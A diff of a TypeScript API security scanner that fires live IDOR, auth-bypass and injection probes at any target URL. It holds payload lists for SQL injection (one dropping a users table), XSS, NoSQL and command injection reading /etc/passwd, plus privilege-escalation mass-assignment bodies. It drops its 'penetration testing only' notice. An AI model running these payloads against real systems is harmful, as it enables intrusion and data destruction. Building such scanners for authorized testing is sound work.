@@ -1,12 +1,23 @@
 /**
- * Professional-Grade API Security Scanner
- * For Security Auditing and Penetration Testing Only
+ * Production-Ready API Security Scanner
+ * REAL HTTP-Based Security Testing Tool
  * 
  * Features:
- * - REST API Testing (IDOR, Auth, Data Exposure, Rate Limiting, Mass Assignment, etc.)
- * - GraphQL-Specific Testing (Introspection, DoS, Field Suggestion, BOLA)
- * - JWT Security Testing (None Algorithm, Weak Secret, Algorithm Confusion)
- * - API Discovery (OpenAPI/Swagger, GraphQL, Versioning)
+ * - IDOR/BOLA (Broken Object Level Authorization) Testing
+ * - Broken Authentication & JWT Security Testing  
+ * - Injection Testing (SQLi, NoSQL, XSS, Command Injection)
+ * - Mass Assignment Vulnerability Detection
+ * - CORS Misconfiguration Testing
+ * - SSL/TLS & Security Header Analysis
+ * - Rate Limiting Detection
+ * - Information Disclosure Detection
+ * 
+ * API Endpoints:
+ * - POST /api/scan          - Full comprehensive security scan
+ * - POST /api/test/idor     - IDOR vulnerability testing only
+ * - POST /api/test/auth     - Authentication bypass testing only
+ * - POST /api/test/injection - Injection vulnerability testing only
+ * - GET  /health            - Health check endpoint
  */
 
 import { createServer, IncomingMessage, ServerResponse } from 'node:http';
@@ -15,1811 +26,2246 @@ import { createServer, IncomingMessage, ServerResponse } from 'node:http';
 // Type Definitions
 // ============================================================================
 
-interface ApiScanConfig {
+interface APIScanResult {
+  vulnerabilityType: string;
+  endpoint: string;
+  method: string;
+  severity: 'critical' | 'high' | 'medium' | 'low';
+  evidence: {
+    requestUrl: string;
+    requestHeaders: Record<string, string>;
+    requestBody?: string;
+    responseStatus: number;
+    responseBody: string;
+    responseTime: number;
+    [key: string]: unknown;
+  };
+  remediation: string;
+  description?: string;
+  owaspCategory?: string;
+  cvssScore?: number;
+}
+
+interface ScanRequest {
   targetUrl: string;
-  scanTypes: Array<'rest' | 'graphql' | 'jwt' | 'discovery'>;
+  scanTypes?: Array<'idor' | 'auth' | 'injection' | 'mass-assignment' | 'cors' | 'headers' | 'rate-limit' | 'all'>;
   customHeaders?: Record<string, string>;
   authToken?: string;
-  rateLimitDelay?: number;
+  endpoints?: string[];
   maxRequests?: number;
+  rateLimitDelay?: number;
 }
 
-interface VulnerabilityFinding {
-  id: string;
-  title: string;
-  severity: 'critical' | 'high' | 'medium' | 'low' | 'info';
-  category: string;
-  description: string;
-  evidence?: string;
-  remediation: string;
-  request?: {
-    method: string;
-    url: string;
-    headers?: Record<string, string>;
-    body?: string;
-  };
-  response?: {
-    status: number;
-    headers?: Record<string, string>;
-    body?: string;
-  };
-  cve?: string;
-  references?: string[];
-}
-
-interface ScanResult {
-  id: string;
-  config: ApiScanConfig;
-  status: 'idle' | 'running' | 'completed' | 'error';
-  startTime?: Date;
-  endTime?: Date;
-  findings: VulnerabilityFinding[];
-  summary: {
+interface ScanResponse {
+  success: boolean;
+  scanId?: string;
+  results?: APIScanResult[];
+  summary?: {
     totalFindings: number;
     critical: number;
     high: number;
     medium: number;
     low: number;
-    info: number;
+    riskScore: number;
+    duration: number;
+    requestsMade: number;
   };
-  discoveredEndpoints: DiscoveredEndpoint[];
-  progress: {
-    currentPhase: string;
-    completedChecks: number;
-    totalChecks: number;
-    percentage: number;
-  };
-}
-
-interface DiscoveredEndpoint {
-  url: string;
-  method: string;
-  type: 'rest' | 'graphql' | 'websocket' | 'unknown';
-  authRequired: boolean;
-  parameters?: string[];
-  discoveredBy: string;
-}
-
-interface JwtAnalysisResult {
-  token: string;
-  header: Record<string, unknown>;
-  payload: Record<string, unknown>;
-  issues: Array<{
-    severity: string;
-    issue: string;
-    description: string;
-  }>;
-  isValid: boolean;
-  algorithm: string;
-  expiresAt?: Date;
-}
-
-interface ApiResponse<T = unknown> {
-  success: boolean;
-  data?: T;
+  targetInfo?: TargetInfo;
   error?: string;
   timestamp: Date;
 }
 
-// ============================================================================
-// Common API Paths for Discovery
-// ============================================================================
-
-const COMMON_API_PATHS = [
-  // REST API paths
-  '/api', '/api/v1', '/api/v2', '/api/v3',
-  '/rest', '/rest/v1', '/rest/v2',
-  '/v1', '/v2', '/v3',
-  // OpenAPI/Swagger
-  '/swagger.json', '/swagger.yaml', '/api-docs', '/api-docs/json',
-  '/swagger-ui.html', '/swagger/', '/docs', '/openapi.json',
-  '/api/swagger.json', '/api/docs', '/api/swagger-ui',
-  // GraphQL
-  '/graphql', '/graphiql', '/playground', '/api/graphql',
-  '/query', '/gql', '/api/gql',
-  // Authentication
-  '/auth', '/auth/login', '/auth/register', '/auth/logout',
-  '/login', '/logout', '/register', '/signup', '/signin',
-  '/oauth', '/oauth2', '/token', '/api/auth', '/api/token',
-  '/api/login', '/api/register', '/api/logout',
-  // Users
-  '/users', '/user', '/users/me', '/me', '/profile',
-  '/api/users', '/api/user', '/api/users/me', '/api/me', '/api/profile',
-  '/admin/users', '/admin/user',
-  // Resources
-  '/items', '/products', '/posts', '/articles', '/comments',
-  '/orders', '/payments', '/transactions', '/accounts',
-  '/files', '/uploads', '/downloads', '/images',
-  '/api/items', '/api/products', '/api/posts', '/api/orders',
-  // Admin
-  '/admin', '/admin/dashboard', '/admin/settings', '/admin/config',
-  '/api/admin', '/api/admin/dashboard', '/api/admin/settings',
-  // Health/Monitoring
-  '/health', '/status', '/ping', '/metrics', '/info',
-  '/actuator', '/actuator/health', '/actuator/info', '/actuator/env',
-  '/api/health', '/api/status', '/api/ping', '/api/metrics',
-  // Debug/Test
-  '/debug', '/test', '/testing', '/dev', '/sandbox',
-  '/api/debug', '/api/test', '/.env', '/config', '/backup',
-  // Database
-  '/db', '/database', '/phpmyadmin', '/pgadmin', '/mongo-express',
-  // WebSocket
-  '/ws', '/socket', '/socket.io', '/realtime', '/live'
-];
-
-const COMMON_GRAPHQL_QUERIES = [
-  // Introspection query
-  `{
-    __schema {
-      types {
-        name
-        kind
-        fields {
-          name
-          args {
-            name
-            type { name kind }
-          }
-        }
-      }
-      queryType { name }
-      mutationType { name }
-      subscriptionType { name }
-    }
-  }`,
-  // Simplified introspection
-  `{ __schema { queryType { name } } }`,
-  // Field suggestion test
-  `{ user(id: "1") { __typename } }`
-];
+interface TargetInfo {
+  url: string;
+  statusCode: number;
+  server?: string;
+  technologies: string[];
+  hasHttps: boolean;
+  corsPolicy?: {
+    allowOrigin?: string;
+    allowCredentials?: string;
+  };
+  securityHeaders: Record<string, boolean>;
+}
 
 // ============================================================================
-// IDOR Test Payloads
+// Constants & Payloads
 // ============================================================================
 
 const IDOR_TEST_IDS = [
-  { type: 'sequential', values: ['1', '2', '3', '4', '5', '10', '100', '999'] },
-  { type: 'uuid', values: [
-    '00000000-0000-0000-0000-000000000001',
-    '00000000-0000-0000-0000-000000000002',
-    '123e4567-e89b-12d3-a456-426614174000',
-    'ffffffff-ffff-ffff-ffff-ffffffffffff'
-  ]},
-  { type: 'manipulation', values: [
-    '../1', '..%2f1', '%2e%2e/1', '..;/1',
-    'null', 'undefined', 'true', 'false',
-    '0', '-1', '-999', '2147483647', '-2147483648'
-  ]}
+  // Sequential IDs
+  '1', '2', '3', '4', '5', '10', '100', '999', '9999',
+  // UUID patterns
+  '00000000-0000-0000-0000-000000000001',
+  '00000000-0000-0000-0000-000000000002',
+  // Edge cases
+  '0', '-1', '-999', '2147483647', '-2147483648',
+  // Special values
+  'null', 'undefined', 'true', 'false',
+  // Admin/user escalation attempts
+  'admin', 'administrator', 'root', 'superuser', 'system',
+  'self', 'current', 'me', 'my', 'default',
+  // Path traversal in ID
+  '../1', '..%2f1', '%2e%2e/1', '..;/1'
+];
+
+const SQL_INJECTION_PAYLOADS = [
+  "' OR '1'='1",
+  '" OR "1"="1',
+  "'; DROP TABLE users; --",
+  "' UNION SELECT NULL--",
+  "1' OR '1'='1' /*",
+  "' UNION SELECT username,password FROM users--",
+  "1; SELECT * FROM users",
+  "' OR 1=1--",
+  "') OR ('1'='1",
+  "' OR ''='",
+  "1' AND '1'='1",
+  "admin'--",
+  "' OR 1=1#",
+  "1' ORDER BY 1--",
+  "1' HAVING 1=1--"
+];
+
+const NOSQL_INJECTION_PAYLOADS = [
+  '{"$gt": ""}',
+  '{"$ne": null}',
+  '{"$where": "true"}',
+  '{"$gt": undefined}',
+  '{"$regex": ".*"}',
+  '{"$in": [true]}',
+  '{"$exists": true}'
+];
+
+const XSS_PAYLOADS = [
+  '<script>alert(1)</script>',
+  '<img src=x onerror=alert(1)>',
+  'javascript:alert(1)',
+  '"<script>alert(1)</script>',
+  '<svg onload=alert(1)>',
+  "'-alert(1)-'",
+  '<img/src=x onerror=alert(1)>',
+  '<body onload=alert(1)>',
+  '{{7*7}}',
+  '${7*7}'
+];
+
+const COMMAND_INJECTION_PAYLOADS = [
+  '; ls',
+  '| ls',
+  '$(ls)',
+  '`ls`',
+  '&& ls',
+  '|| ls',
+  '; cat /etc/passwd',
+  '| cat /etc/passwd',
+  '$(cat /etc/passwd)',
+  '; whoami',
+  '| whoami',
+  '&& whoami'
+];
+
+// eslint-disable-next-line @typescript-eslint/no-explicit-any
+const MASS_ASSIGNMENT_PAYLOADS: Record<string, any>[] = [
+  // Privilege escalation
+  {
+    username: 'testuser',
+    email: 'test@test.com',
+    isAdmin: true,
+    role: 'admin',
+    verified: true,
+    credits: 99999,
+    permission_level: 999
+  },
+  // Role manipulation
+  {
+    email: 'attacker@evil.com',
+    role_id: 1,
+    is_admin: true,
+    is_superuser: true,
+    groups: ['admin']
+  },
+  // Financial manipulation
+  {
+    balance: 999999.99,
+    account_type: 'premium',
+    subscription: 'enterprise'
+  },
+  // Prototype pollution attempt
+  {
+    __proto__: { admin: true },
+    ['constructor']: { prototype: { isAdmin: true } }
+  }
+];
+
+const CORS_TEST_ORIGINS = [
+  'https://evil.com',
+  'https://attacker.com',
+  'null',
+  'https://malicious-site.com',
+  'http://localhost:3000'
+];
+
+const COMMON_ENDPOINTS = [
+  '/api/users',
+  '/api/user',
+  '/api/products',
+  '/api/items',
+  '/api/posts',
+  '/api/orders',
+  '/api/accounts',
+  '/api/profiles',
+  '/users',
+  '/products',
+  '/orders',
+  '/accounts',
+  '/v1/users',
+  '/v1/orders',
+  '/rest/users',
+  '/rest/orders'
 ];
 
 // ============================================================================
-// Injection Payloads
+// HTTP Request Helper
 // ============================================================================
 
-const INJECTION_PAYLOADS = [
-  { category: 'sql', payloads: ["'", '"', "' OR '1'='1", '" OR "1"="1', "'; DROP TABLE users; --", "' UNION SELECT NULL--", "1' OR '1'='1' /*"] },
-  { category: 'nosql', payloads: [{ "$gt": "" }, { "$ne": null }, { "$where": "true" }, {"$gt": undefined}] },
-  { category: 'xss', payloads: ['<script>alert(1)</script>', '<img src=x onerror=alert(1)>', 'javascript:alert(1)', '"<script>alert(1)</script>'] },
-  { category: 'path_traversal', payloads: ['../../../etc/passwd', '..\\..\\..\\windows\\system32\\config\\sam', '....//....//....//etc/passwd', '%2e%2e%2fetc%2fpasswd'] },
-  { category: 'command_injection', payloads: ['; ls', '| ls', '$(ls)', '`ls`', '&& ls', '|| ls'] },
-  { category: 'ssti', payloads: ['{{7*7}}', '${7*7}', '#{7*7}', '{{config}}', '${_self.env}'] },
-  { category: 'ldap', payloads: ['*)(&(', '*)(|(objectClass=*))', '*)(uid=*))', '(|(uid=*)'] }
-];
+async function makeHttpRequest(
+  url: string,
+  options: RequestInit & { timeout?: number } = {}
+): Promise<{ response: Response; body: string; responseTimeMs: number }> {
+  const timeout = options.timeout || 10000;
+  const controller = new AbortController();
+  const timeoutId = setTimeout(() => controller.abort(), timeout);
 
-// ============================================================================
-// APIScannerEngine Class
-// ============================================================================
-
-class APIScannerEngine {
-  private scans: Map<string, ScanResult> = new Map();
-
-  /**
-   * Creates a new API security scan session
-   */
-  createScan(config: ApiScanConfig): ApiResponse {
-    try {
-      const scanId = this.generateId();
-      
-      const scan: ScanResult = {
-        id: scanId,
-        config,
-        status: 'idle',
-        findings: [],
-        summary: {
-          totalFindings: 0,
-          critical: 0,
-          high: 0,
-          medium: 0,
-          low: 0,
-          info: 0
-        },
-        discoveredEndpoints: [],
-        progress: {
-          currentPhase: 'initialized',
-          completedChecks: 0,
-          totalChecks: this.calculateTotalChecks(config),
-          percentage: 0
-        }
-      };
-
-      this.scans.set(scanId, scan);
-
-      return {
-        success: true,
-        data: { scanId, estimatedChecks: scan.progress.totalChecks },
-        timestamp: new Date()
-      };
-    } catch (error) {
-      return {
-        success: false,
-        error: error instanceof Error ? error.message : 'Failed to create scan',
-        timestamp: new Date()
-      };
-    }
-  }
-
-  /**
-   * Runs a comprehensive API security scan
-   */
-  async runScan(scanId: string): Promise<ApiResponse> {
-    const scan = this.scans.get(scanId);
-
-    if (!scan) {
-      return { success: false, error: 'Scan not found', timestamp: new Date() };
-    }
-
-    if (scan.status === 'running') {
-      return { success: false, error: 'Scan already running', timestamp: new Date() };
-    }
-
-    scan.status = 'running';
-    scan.startTime = new Date();
-
-    try {
-      const { targetUrl, scanTypes, customHeaders, authToken, maxRequests = 500 } = scan.config;
-
-      let requestsMade = 0;
-
-      // Build base headers
-      const headers: Record<string, string> = {
-        'User-Agent': 'APISecurityScanner/1.0',
-        'Accept': 'application/json, */*',
-        ...(customHeaders || {})
-      };
-
-      if (authToken) {
-        headers['Authorization'] = `Bearer ${authToken}`;
-      }
-
-      // Run selected scan types
-      if (scanTypes.includes('discovery') || scanTypes.length === 0) {
-        if (requestsMade < maxRequests) {
-          scan.progress.currentPhase = 'API Discovery';
-          const discoveryResults = await this.runApiDiscovery(targetUrl, headers);
-          scan.discoveredEndpoints.push(...discoveryResults.endpoints);
-          scan.findings.push(...discoveryResults.findings);
-          requestsMade += discoveryResults.requestsMade;
-          scan.progress.completedChecks += 5;
-          scan.progress.percentage = Math.round((scan.progress.completedChecks / scan.progress.totalChecks) * 100);
-        }
-      }
-      
-      if (scanTypes.includes('rest') && requestsMade < maxRequests) {
-        scan.progress.currentPhase = 'REST API Testing';
-        const restResults = await this.runRestTests(targetUrl, headers, scan.discoveredEndpoints, maxRequests - requestsMade);
-        scan.findings.push(...restResults.findings);
-        scan.discoveredEndpoints.push(...restResults.newEndpoints);
-        requestsMade += restResults.requestsMade;
-        scan.progress.completedChecks += 15;
-        scan.progress.percentage = Math.round((scan.progress.completedChecks / scan.progress.totalChecks) * 100);
-      }
-
-      if (scanTypes.includes('graphql') && requestsMade < maxRequests) {
-        scan.progress.currentPhase = 'GraphQL Testing';
-        const graphqlResults = await this.runGraphQLTests(targetUrl, headers, maxRequests - requestsMade);
-        scan.findings.push(...graphqlResults.findings);
-        scan.discoveredEndpoints.push(...graphqlResults.graphqlEndpoints);
-        requestsMade += graphqlResults.requestsMade;
-        scan.progress.completedChecks += 8;
-        scan.progress.percentage = Math.round((scan.progress.completedChecks / scan.progress.totalChecks) * 100);
-      }
-
-      if (scanTypes.includes('jwt') && requestsMade < maxRequests) {
-        scan.progress.currentPhase = 'JWT Analysis';
-        const jwtResults = await this.runJWTTests(targetUrl, headers, authToken);
-        scan.findings.push(...jwtResults.findings);
-        scan.progress.completedChecks += 5;
-        scan.progress.percentage = Math.round((scan.progress.completedChecks / scan.progress.totalChecks) * 100);
-      }
-
-      // Calculate final summary
-      scan.summary = this.calculateSummary(scan.findings);
-      scan.status = 'completed';
-      scan.endTime = new Date();
-
-      return {
-        success: true,
-        data: {
-          ...scan,
-          duration: scan.endTime.getTime() - scan.startTime.getTime(),
-          totalRequests: requestsMade
-        },
-        timestamp: new Date()
-      };
-    } catch (error) {
-      scan.status = 'error';
-      scan.endTime = new Date();
-      scan.summary = this.calculateSummary(scan.findings);
-
-      return {
-        success: false,
-        error: error instanceof Error ? error.message : 'Scan failed',
-        timestamp: new Date(),
-        data: {
-          partialResults: scan,
-          findingsCount: scan.findings.length
-        }
-      };
-    }
-  }
-
-  /**
-   * Gets scan results
-   */
-  getScanStatus(scanId: string): ApiResponse {
-    const scan = this.scans.get(scanId);
-
-    if (!scan) {
-      return { success: false, error: 'Scan not found', timestamp: new Date() };
-    }
-
-    return {
-      success: true,
-      data: scan,
-      timestamp: new Date()
-    };
-  }
-
-  /**
-   * Lists all scans
-   */
-  listScans(): ApiResponse {
-    const scans = Array.from(this.scans.values()).map(s => ({
-      id: s.id,
-      targetUrl: s.config.targetUrl,
-      status: s.status,
-      findingsCount: s.summary.totalFindings,
-      criticalCount: s.summary.critical,
-      highCount: s.summary.high,
-      startTime: s.startTime,
-      endTime: s.endTime
-    }));
-
-    return {
-      success: true,
-      data: { scans, count: scans.length },
-      timestamp: new Date()
-    };
-  }
-
-  /**
-   * Deletes a scan
-   */
-  deleteScan(scanId: string): ApiResponse {
-    if (!this.scans.has(scanId)) {
-      return { success: false, error: 'Scan not found', timestamp: new Date() };
-    }
-
-    this.scans.delete(scanId);
-    return { success: true, data: { deleted: true }, timestamp: new Date() };
-  }
-
-  /**
-   * Analyzes a JWT token
-   */
-  analyzeJwt(token: string): ApiResponse {
-    const analysis = this.analyzeToken(token);
+  try {
+    const startTime = Date.now();
+    const response = await fetch(url, {
+      ...options,
+      signal: controller.signal
+    });
     
-    return {
-      success: true,
-      data: analysis,
-      timestamp: new Date()
-    };
-  }
+    clearTimeout(timeoutId);
+    const responseTimeMs = Date.now() - startTime;
 
-  // =========================================================================
-  // API Discovery Methods
-  // =========================================================================
-
-  /**
-   * Discovers API endpoints and documentation
-   */
-  private async runApiDiscovery(
-    baseUrl: string,
-    headers: Record<string, string>
-  ): Promise<{ endpoints: DiscoveredEndpoint[]; findings: VulnerabilityFinding[]; requestsMade: number }> {
-    const endpoints: DiscoveredEndpoint[] = [];
-    const findings: VulnerabilityFinding[] = [];
-    let requestsMade = 0;
-
-    const cleanUrl = baseUrl.replace(/\/$/, '');
-
-    // Check common documentation endpoints first
-    const docPaths = [
-      '/swagger.json', '/swagger.yaml', '/api-docs', '/api-docs/json',
-      '/openapi.json', '/openapi.yaml', '/docs', '/api-docs/',
-      '/swagger-ui.html', '/redoc', '/swagger/'
-    ];
-
-    for (const path of docPaths) {
-      try {
-        const url = `${cleanUrl}${path}`;
-        const response = await fetch(url, { method: 'GET', headers, signal: AbortSignal.timeout(5000) });
-        requestsMade++;
-
-        if (response.ok) {
-          const contentType = response.headers.get('content-type') || '';
-          
-          endpoints.push({
-            url,
-            method: 'GET',
-            type: 'rest',
-            authRequired: false,
-            discoveredBy: 'documentation-discovery'
-          });
-
-          findings.push({
-            id: this.generateId(),
-            title: 'API Documentation Exposed',
-            severity: 'medium',
-            category: 'information-disclosure',
-            description: `API documentation available at ${url}`,
-            evidence: `Status: ${response.status}, Content-Type: ${contentType}`,
-            remediation: 'Restrict access to API documentation in production environments',
-            request: { method: 'GET', url, headers },
-            response: { status: response.status, headers: Object.fromEntries(response.headers.entries()) }
-          });
-
-          // Parse OpenAPI spec to extract endpoints
-          try {
-            const body = await response.text();
-            if (body.includes('"paths"') || body.includes('"openapi"')) {
-              const spec = JSON.parse(body);
-              if (spec.paths) {
-                for (const [path, methods] of Object.entries(spec.paths)) {
-                  const methodObj = methods as Record<string, unknown>;
-                  for (const method of Object.keys(methodObj)) {
-                    if (['get', 'post', 'put', 'delete', 'patch'].includes(method)) {
-                      endpoints.push({
-                        url: `${cleanUrl}${path}`,
-                        method: method.toUpperCase(),
-                        type: 'rest',
-                        authRequired: false,
-                        discoveredBy: 'openapi-spec'
-                      });
-                    }
-                  }
-                }
-              }
-            }
-          } catch {
-            // Not valid JSON or not an OpenAPI spec
-          }
-        }
-      } catch {
-        // Endpoint doesn't exist or timeout
-      }
+    let body = '';
+    try {
+      body = await response.text();
+    } catch {
+      body = '';
     }
 
-    // Check GraphQL endpoints
-    const graphqlPaths = ['/graphql', '/api/graphql', '/graphiql', '/playground'];
+    return { response, body, responseTimeMs };
+  } catch (error) {
+    clearTimeout(timeoutId);
+    throw error;
+  }
+}
+
+function generateId(): string {
+  return `scan_${Date.now()}_${Math.random().toString(36).substring(2, 11)}`;
+}
+
+function delay(ms: number): Promise<void> {
+  return new Promise(resolve => setTimeout(resolve, ms));
+}
+
+// ============================================================================
+// IDOR/BOLA Testing Implementation
+// ============================================================================
+
+async function testIDOR(
+  baseUrl: string,
+  endpoint: string,
+  authHeaders: Record<string, string>,
+  maxRequests: number = 50
+): Promise<APIScanResult[]> {
+  const results: APIScanResult[] = [];
+  const cleanBaseUrl = baseUrl.replace(/\/$/, '');
+  let requestsMade = 0;
+
+  console.log(`[IDOR Test] Testing endpoint: ${endpoint}`);
+
+  for (const id of IDOR_TEST_IDS) {
+    if (requestsMade >= maxRequests) break;
+
+    const testUrl = `${cleanBaseUrl}${endpoint}/${encodeURIComponent(id)}`;
     
-    for (const path of graphqlPaths) {
-      try {
-        const url = `${cleanUrl}${path}`;
-        
-        // Try GET first
-        const getResponse = await fetch(url, { 
-          method: 'GET', 
-          headers: { ...headers, 'Accept': 'text/html,application/json' },
-          signal: AbortSignal.timeout(5000) 
-        });
-        requestsMade++;
+    try {
+      const start = Date.now();
+      const { response, body, responseTimeMs } = await makeHttpRequest(testUrl, {
+        method: 'GET',
+        headers: authHeaders,
+        timeout: 5000
+      });
+      requestsMade++;
+      const responseTime = Date.now() - start;
 
-        if (getResponse.ok) {
-          const contentType = getResponse.headers.get('content-type') || '';
-          
-          if (contentType.includes('html') || contentType.includes('json')) {
-            endpoints.push({
-              url,
-              method: 'POST',
-              type: 'graphql',
-              authRequired: false,
-              discoveredBy: 'endpoint-probe'
-            });
-          }
-        }
+      // Check for successful access to potentially unauthorized resource
+      if (response.status === 200 && body.length > 20) {
+        // Heuristics to determine if actual data was returned
+        const isLikelyData = 
+          !body.toLowerCase().includes('not found') &&
+          !body.toLowerCase().includes('unauthorized') &&
+          !body.toLowerCase().includes('forbidden') &&
+          !body.toLowerCase().includes('error') &&
+          !body.toLowerCase().includes('invalid') &&
+          body !== '{}' &&
+          body !== 'null' &&
+          body !== '[]';
 
-        // Try POST with introspection
-        const postResponse = await fetch(url, {
-          method: 'POST',
-          headers: { ...headers, 'Content-Type': 'application/json' },
-          body: JSON.stringify({ query: '{ __schema { queryType { name } } }' }),
-          signal: AbortSignal.timeout(5000)
-        });
-        requestsMade++;
+        const looksLikeJson = body.trim().startsWith('{') || body.trim().startsWith('[');
+        const hasDataFields = /"id"|"name"|"email"|"username"|"data"|"title"|"\w+Id"/.test(body);
 
-        if (postResponse.ok) {
-          endpoints.push({
-            url,
-            method: 'POST',
-            type: 'graphql',
-            authRequired: false,
-            discoveredBy: 'introspection-test'
-          });
-        }
-      } catch {
-        // Not a GraphQL endpoint
-      }
-    }
+        if (isLikelyData && (looksLikeJson || hasDataFields || body.length > 50)) {
+          const severity: 'critical' | 'high' | 'medium' | 'low' = 
+            ['admin', 'root', 'administrator'].includes(id.toLowerCase()) ? 'critical' :
+            ['0', '-1', '-999'].includes(id) ? 'critical' : 'high';
 
-    // Probe common API paths
-    for (const path of COMMON_API_PATHS.slice(0, 50)) { // Limit for performance
-      try {
-        const url = `${cleanUrl}${path}`;
-        const response = await fetch(url, { method: 'GET', headers, signal: AbortSignal.timeout(3000), redirect: 'manual' });
-        requestsMade++;
-
-        if ([200, 301, 302, 303, 307, 308].includes(response.status)) {
-          endpoints.push({
-            url,
+          results.push({
+            vulnerabilityType: 'idor',
+            endpoint: `${endpoint}/${id}`,
             method: 'GET',
-            type: path.toLowerCase().includes('graphql') ? 'graphql' : 'rest',
-            authRequired: response.status === 401 || response.status === 403,
-            discoveredBy: 'path-enumeration'
+            severity,
+            evidence: {
+              requestUrl: testUrl,
+              requestHeaders: authHeaders,
+              responseStatus: response.status,
+              responseBody: body.substring(0, 500),
+              responseTime,
+              testedId: id
+            },
+            description: `Resource accessible with manipulated ID "${id}". This indicates Broken Object Level Authorization (BOLA) allowing access to other users' resources.`,
+            remediation: 'Implement proper authorization checks ensuring users can only access their own resources. Validate ownership at the business logic layer.',
+            owaspCategory: 'API01:2023 - Broken Object Level Authorization',
+            cvssScore: severity === 'critical' ? 8.6 : 7.5
           });
         }
-      } catch {
-        // Path doesn't exist
       }
+      
+      // Small delay to avoid overwhelming the server
+      await delay(50);
+    } catch (error) {
+      // Request failed, continue to next test
+      console.log(`[IDOR Test] Request failed for ID ${id}: ${error instanceof Error ? error.message : 'Unknown error'}`);
     }
-
-    return { endpoints, findings, requestsMade };
   }
 
-  // =========================================================================
-  // REST API Testing Methods
-  // =========================================================================
+  console.log(`[IDOR Test] Found ${results.length} potential IDOR vulnerabilities`);
+  return results;
+}
 
-  /**
-   * Runs REST API security tests
-   */
-  private async runRestTests(
-    baseUrl: string,
-    headers: Record<string, string>,
-    existingEndpoints: DiscoveredEndpoint[],
-    maxRequests: number
-  ): Promise<{ findings: VulnerabilityFinding[]; newEndpoints: DiscoveredEndpoint[]; requestsMade: number }> {
-    const findings: VulnerabilityFinding[] = [];
-    const newEndpoints: DiscoveredEndpoint[] = [];
-    let requestsMade = 0;
+// ============================================================================
+// Broken Authentication Testing Implementation
+// ============================================================================
 
-    const cleanUrl = baseUrl.replace(/\/$/, '');
+async function testBrokenAuth(
+  baseUrl: string,
+  endpoints: string[],
+  authHeaders: Record<string, string>,
+  maxRequests: number = 30
+): Promise<APIScanResult[]> {
+  const results: APIScanResult[] = [];
+  const cleanBaseUrl = baseUrl.replace(/\/$/, '');
+  let requestsMade = 0;
 
-    // Find resource endpoints to test
-    const resourceEndpoints = existingEndpoints.filter(e => 
-      e.type === 'rest' && 
-      /\/(users?|items?|products?|posts?|orders?|accounts?)$/i.test(e.url.replace(cleanUrl, ''))
-    );
+  const testEndpoints = endpoints.length > 0 ? endpoints : COMMON_ENDPOINTS.slice(0, 5);
 
-    // If no specific resource endpoints, use common patterns
-    const testEndpoints = resourceEndpoints.length > 0 
-      ? resourceEndpoints 
-      : [
-          { url: `${cleanUrl}/api/users`, method: 'GET', type: 'rest' as const, authRequired: false },
-          { url: `${cleanUrl}/api/products`, method: 'GET', type: 'rest' as const, authRequired: false },
-          { url: `${cleanUrl}/api/posts`, method: 'GET', type: 'rest' as const, authRequired: false }
-        ];
+  console.log(`[Auth Test] Testing ${testEndpoints.length} endpoints`);
 
-    // === IDOR Testing ===
-    for (const endpoint of testEndpoints.slice(0, 3)) {
-      if (requestsMade >= maxRequests) break;
+  for (const endpoint of testEndpoints) {
+    if (requestsMade >= maxRequests) break;
 
-      for (const idGroup of IDOR_TEST_IDS) {
-        if (requestsMade >= maxRequests) break;
+    const testUrl = `${cleanBaseUrl}${endpoint}`;
 
-        for (const id of idGroup.values.slice(0, 3)) {
-          if (requestsMade >= maxRequests) break;
-
-          const testUrl = endpoint.url.replace(/\/$/, '') + '/' + id;
-          
-          try {
-            const response = await fetch(testUrl, { 
-              method: 'GET', 
-              headers, 
-              signal: AbortSignal.timeout(5000) 
-            });
-            requestsMade++;
-
-            // Check for IDOR vulnerability
-            if (response.status === 200) {
-              const body = await response.clone().text();
-              
-              // If we can access another user's data without proper auth
-              if (body.length > 50 && !body.includes('not found') && !body.includes('unauthorized')) {
-                findings.push({
-                  id: this.generateId(),
-                  title: 'Potential IDOR Vulnerability',
-                  severity: 'high',
-                  category: 'idor',
-                  description: `Resource accessible with manipulated ID (${idGroup.type}: ${id})`,
-                  evidence: `URL: ${testUrl}, Status: ${response.status}, Response length: ${body.length}`,
-                  remediation: 'Implement proper authorization checks ensuring users can only access their own resources',
-                  request: { method: 'GET', url: testUrl, headers },
-                  response: { status: response.status, body: body.substring(0, 500) }
-                });
-              }
-            }
-          } catch {
-            // Request failed
-          }
-        }
-      }
-    }
-
-    // === HTTP Method Tampering ===
-    for (const endpoint of testEndpoints.slice(0, 2)) {
-      if (requestsMade >= maxRequests) break;
-
-      const dangerousMethods = ['PUT', 'DELETE', 'PATCH'];
-      
-      for (const method of dangerousMethods) {
-        if (requestsMade >= maxRequests) break;
-
-        try {
-          const response = await fetch(endpoint.url, {
-            method,
-            headers: { ...headers, 'Content-Type': 'application/json' },
-            body: '{}',
-            signal: AbortSignal.timeout(5000)
-          });
-          requestsMade++;
-
-          // If dangerous methods work without proper auth
-          if ([200, 201, 204].includes(response.status)) {
-            findings.push({
-              id: this.generateId(),
-              title: 'HTTP Method Tampering - Unsafe Method Allowed',
-              severity: 'high',
-              category: 'misconfiguration',
-              description: `HTTP ${method} allowed on ${endpoint.url} without proper authorization`,
-              evidence: `Method: ${method}, Status: ${response.status}`,
-              remediation: 'Restrict HTTP methods using proper middleware and CORS configuration',
-              request: { method, url: endpoint.url, headers, body: '{}' },
-              response: { status: response.status }
-            });
-          }
-        } catch {
-          // Request failed
-        }
-      }
-    }
-
-    // === Parameter Pollution ===
-    for (const endpoint of testEndpoints.slice(0, 2)) {
-      if (requestsMade >= maxRequests) break;
-
-      const polluteParams = ['id', 'user_id', 'page', 'limit', 'sort'];
-      
-      for (const param of polluteParams.slice(0, 2)) {
-        if (requestsMade >= maxRequests) break;
-
-        try {
-          const pollutedUrl = `${endpoint.url}?${param}=1&${param}=2`;
-          const response = await fetch(pollutedUrl, {
-            method: 'GET',
-            headers,
-            signal: AbortSignal.timeout(5000)
-          });
-          requestsMade++;
-
-          if (response.status === 200) {
-            const body = await response.text();
-            
-            // Check if parameter pollution had any effect
-            if (body.includes('1') && body.includes('2')) {
-              findings.push({
-                id: this.generateId(),
-                title: 'HTTP Parameter Pollution',
-                severity: 'medium',
-                category: 'injection',
-                description: `Parameter "${param}" accepts multiple values which may cause unexpected behavior`,
-                evidence: `URL: ${pollutedUrl}`,
-                remediation: 'Use parameter allowlists and validate/sanitize all input parameters',
-                request: { method: 'GET', url: pollutedUrl, headers },
-                response: { status: response.status, body: body.substring(0, 300) }
-              });
-            }
-          }
-        } catch {
-          // Request failed
-        }
-      }
-    }
-
-    // === Broken Authentication Tests ===
-    // Test without authentication
